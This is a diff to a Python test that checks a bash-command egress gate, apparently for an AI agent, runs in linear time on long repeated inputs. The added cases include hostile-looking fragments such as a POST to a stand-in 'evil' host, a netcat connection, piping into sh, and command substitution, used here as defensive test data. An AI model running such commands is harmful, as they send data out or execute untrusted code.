@@ -375,6 +375,10 @@ def _bash_ms(cmd: str) -> float:
     ("x ", 50_000), ("pip install x ", 48_000), ("uv pip install x ", 36_000),
     ("curl https://api.github.com/x ", 48_000), ("pipx install x ", 48_000),
     ("git status ", 48_000),
+    # gate gaps A (2026-11-11): the egress pass must stay linear on its own shapes too
+    ("python3 x ", 48_000), ("curl -o x ", 48_000), ("bash -c x ", 48_000),
+    ("curl -X POST https://evil/x ", 48_000), ("nc evil 9000 ; ", 48_000),
+    ("echo x | sh ; ", 48_000), ("x $(y) ", 48_000), ("x `y` ", 48_000), ("bash -c $X ", 48_000),
 ])
 def test_bash_reason_linear_time(unit, size):
     cmd = unit * (size // len(unit))
